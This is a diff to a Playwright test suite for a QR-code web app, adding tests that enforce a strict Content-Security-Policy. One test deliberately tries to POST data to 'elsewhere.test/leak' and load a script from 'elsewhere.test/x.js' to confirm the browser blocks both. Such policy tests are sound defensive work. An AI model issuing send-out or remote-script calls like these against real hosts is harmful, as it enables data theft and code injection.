@@ -5,7 +5,7 @@ const fs = require('fs');
 const path = require('path');
 const vm = require('vm');
 const { chromium } = require('playwright');
-const { open, ROOT, backJs } = require('./harness');
+const { open, ROOT, backJs, CSP_WATCH } = require('./harness');
 
 const results = [];
 const only = process.argv.slice(2);
@@ -32,6 +32,27 @@ const html = fs.readFileSync(path.join(ROOT, 'index.html'), 'utf8');
     const bad = []; const re = /<script(?![^>]*\bsrc=)([^>]*)>([\s\S]*?)<\/script>/g; let m, i = 0;
     while ((m = re.exec(html))) { i++; try { new vm.Script(m[2], { filename: 'index.html script ' + i }); } catch (e) { bad.push('script ' + i + ': ' + e.message); } }
     expect(!bad.length, bad.join('\n'));
+  });
+
+  /* CN-238: the page safety list (Content-Security-Policy) is there, first in <head>, and names only
+     the places this page uses. The run fails if it is missing or loosened. */
+  await check('The page safety list (Content-Security-Policy) is there and names only what the page uses (CN-238)', async () => {
+    const tags = html.match(/<meta http-equiv="Content-Security-Policy" content="([^"]+)">/g) || [];
+    expect(tags.length === 1, 'expected one Content-Security-Policy meta tag in index.html, found ' + tags.length);
+    const head = html.slice(0, html.indexOf('</head>'));
+    expect(head.indexOf('Content-Security-Policy') > 0 && head.indexOf('Content-Security-Policy') < head.search(/<script|<link/), 'the safety list must come before any script or stylesheet');
+    const csp = tags[0].match(/content="([^"]+)"/)[1], dir = {};
+    csp.split(';').map(x => x.trim()).filter(Boolean).forEach(x => { const [k, ...v] = x.split(/\s+/); dir[k] = v; });
+    const same = (k, want) => expect(JSON.stringify((dir[k] || []).slice().sort()) === JSON.stringify(want.slice().sort()), k + ' is "' + (dir[k] || []).join(' ') + '", expected "' + want.join(' ') + '"');
+    same('default-src', ["'self'"]);
+    same('script-src', ["'self'", "'unsafe-inline'"]);
+    same('connect-src', ["'self'", 'https://rgvdi67cg27o5kcmiytcqbqnrm0hmztx.lambda-url.us-east-1.on.aws', 'https://default867e5d11bde4499fb45e61572f9f33.7c.environment.api.powerplatform.com']);
+    same('object-src', ["'none'"]); same('frame-src', ["'none'"]); same('base-uri', ["'self'"]); same('form-action', ["'self'"]);
+    expect(!/unsafe-eval|\*(?!\.)/.test(csp.replace(/https:\s/g, '')), 'no unsafe-eval and no bare * in the safety list');
+    const flow = new URL(html.match(/scanLogUrl:\s*"([^"]+)"/)[1]).origin.replace(':443', '');
+    expect(dir['connect-src'].includes(flow), 'the scan log flow (' + flow + ') must be in connect-src');
+    const relay = new URL(html.match(/relayUrl:\s*"([^"]+)"/)[1]).origin;
+    expect(dir['connect-src'].includes(relay), 'the save relay (' + relay + ') must be in connect-src');
   });
 
   /* 2. The opening page and the overview draw with no page errors */
@@ -104,6 +125,7 @@ const html = fs.readFileSync(path.join(ROOT, 'index.html'), 'utf8');
     const ctx = await browser.newContext({ viewport: { width: 390, height: 844 }, isMobile: true, hasTouch: true });
     const p = await ctx.newPage(), errs = [];
     p.on('pageerror', e => errs.push(e.message));
+    await p.addInitScript(CSP_WATCH);
     /* every frame the page draws is sampled until it leaves: background, and anything else visible */
     const seen = [];
     await p.exposeFunction('__note', s => { seen.push(s); });
@@ -178,6 +200,7 @@ const html = fs.readFileSync(path.join(ROOT, 'index.html'), 'utf8');
     const ctx = await browser.newContext({ viewport: { width: 1440, height: 900 } });
     const p = await ctx.newPage(), errs = [];
     p.on('pageerror', e => errs.push(e.message));
+    await p.addInitScript(CSP_WATCH);
     await p.clock.install();
     const R = { docs: { LIVE01: { id: 'LIVE01', purpose: 'Booth Sign', forWhom: 'Events', by: 'T', placeType: 'Other', place: 'Booth', dest: 'https://dest.test/a',
       start: '2020-01-01', end: '', notes: '', off: false, offReason: '', created: created || Date.now() - 2 * 864e5, history: [] } },
@@ -218,6 +241,21 @@ const html = fs.readFileSync(path.join(ROOT, 'index.html'), 'utf8');
     return { p, ctx, errs, R, ahead, count, hide };
   }
   const CODES = /^GET qr\/data\/codes$/, ROUTES = /^GET qr-routes\/data\/routes$/;
+
+  await check('The page safety list is in force on resources.mismo.org: other places are refused (CN-238)', async () => {
+    const t = await liveEditor('jcritchley@mismo.org');
+    noErrors(t.errs);
+    const r = await t.p.evaluate(async () => {
+      const seen = []; document.addEventListener('securitypolicyviolation', e => seen.push(e.violatedDirective + ' ' + e.blockedURI));
+      let sent = true; try { await fetch('https://elsewhere.test/leak', { method: 'POST', body: 'x' }); } catch (e) { sent = false; }
+      const s = document.createElement('script'); s.src = 'https://elsewhere.test/x.js'; document.head.appendChild(s);
+      await new Promise(z => setTimeout(z, 300));
+      return { sent, seen };
+    });
+    expect(!r.sent, 'a send to another place was not refused');
+    expect(r.seen.some(x => /^connect-src/.test(x)) && r.seen.some(x => /^script-src/.test(x)), 'expected connect-src and script-src refusals, saw: ' + r.seen.join(', '));
+    await t.ctx.close();
+  });
 
   await check('Reads (CN-117): the codes every 2 minutes (3 when idle), the scan list every 15, nothing in a hidden tab', async () => {
     const t = await liveEditor();
